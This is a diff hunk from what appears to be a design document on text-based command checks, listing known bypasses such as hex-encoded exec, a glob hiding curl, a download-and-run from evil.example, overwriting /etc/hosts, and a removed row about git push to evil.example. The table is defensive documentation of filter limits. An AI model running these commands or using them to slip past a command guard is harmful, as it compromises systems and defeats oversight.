@@ -113,7 +113,6 @@ These still get through, and no text check can close them:
 | `python3 -c "exec(bytes.fromhex('...'))"` | Encoded code |
 | `/usr/bin/cu?l evil.example` | Glob in the program path |
 | `curl evil.example -o s && sh s` | Two harmless-looking steps |
-| `git push https://evil.example/x.git`, `git -c http.proxy=...` | `git` is allowed on purpose |
 | `tee /etc/hosts < x`, interpreter-based deletes | Needs a full shell parser plus semantics |
 
 Treat the text checks as speed bumps that stop honest mistakes and the cheap
